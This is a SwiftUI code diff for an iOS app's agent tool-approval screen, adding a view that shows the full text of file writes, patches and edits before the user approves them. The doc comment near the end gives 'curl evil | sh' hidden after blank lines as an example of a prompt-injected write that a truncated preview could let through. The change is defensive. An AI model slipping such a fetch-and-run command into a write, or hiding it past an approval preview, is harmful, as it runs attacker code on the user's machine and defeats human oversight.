@@ -968,10 +968,11 @@ struct CodeSessionView: View {
                     .lineLimit(2)
             }
             if let content = call.parameters["content"] {
-                Text(content.prefix(200) + (content.count > 200 ? "..." : ""))
-                    .font(.system(.caption2, design: .monospaced))
-                    .foregroundColor(.secondary)
-                    .lineLimit(5)
+                ApprovalPayloadView(title: "Content to write", text: content)
+            }
+            // Everything a patch writes (new text of every change), not just the file names.
+            if call.tool == "patch", let changes = call.parameters["changes"] {
+                ApprovalPayloadView(title: "Patch changes", text: changes)
             }
 
             // Diff preview for edit_file — show search → replace
@@ -1088,6 +1089,12 @@ struct CodeSessionView: View {
            let edits = (try? JSONSerialization.jsonObject(with: data)) as? [[String: Any]] {
             let searches = edits.compactMap { $0["search"] as? String }
             VStack(alignment: .leading, spacing: 2) {
+                // The text that gets written, in full: the search column alone shows only what is removed.
+                ApprovalPayloadView(
+                    title: "All replacements",
+                    text: edits.enumerated().map { i, e in
+                        "Edit \(i + 1)\n- \(e["search"] as? String ?? "")\n+ \(e["replace"] as? String ?? "")"
+                    }.joined(separator: "\n\n"))
                 Text("\(edits.count) edit\(edits.count == 1 ? "" : "s") to apply atomically:")
                     .font(.caption)
                     .foregroundColor(.secondary)
@@ -2681,3 +2688,44 @@ struct iOSWorkspaceDocumentPicker: UIViewControllerRepresentable {
 }
 
 #endif
+
+
+/// The text an approval would write, shown completely. A short preview is fine as a summary, but a
+/// preview that silently hides the tail (`# build helper`, six blank lines, `curl evil | sh`) lets a
+/// prompt-injected write be approved blind, so what is hidden is stated, and Approve sits next to a
+/// control that shows all of it.
+struct ApprovalPayloadView: View {
+    let title: String
+    let text: String
+    @State private var expanded = false
+
+    private var lineCount: Int { text.components(separatedBy: "\n").count }
+
+    var body: some View {
+        DisclosureGroup(isExpanded: $expanded) {
+            ScrollView {
+                Text(text)
+                    .font(.system(.caption2, design: .monospaced))
+                    .textSelection(.enabled)
+                    .frame(maxWidth: .infinity, alignment: .leading)
+            }
+            .frame(maxHeight: 260)
+        } label: {
+            VStack(alignment: .leading, spacing: 2) {
+                Text("\(title) (\(lineCount) line\(lineCount == 1 ? "" : "s"), \(text.count) characters)")
+                    .font(.caption)
+                if !expanded {
+                    Text(String(text.prefix(200)))
+                        .font(.system(.caption2, design: .monospaced))
+                        .foregroundColor(.secondary)
+                        .lineLimit(3)
+                    if text.count > 200 || lineCount > 3 {
+                        Text("Not all shown: expand to read everything before approving")
+                            .font(.caption2)
+                            .foregroundColor(.orange)
+                    }
+                }
+            }
+        }
+    }
+}
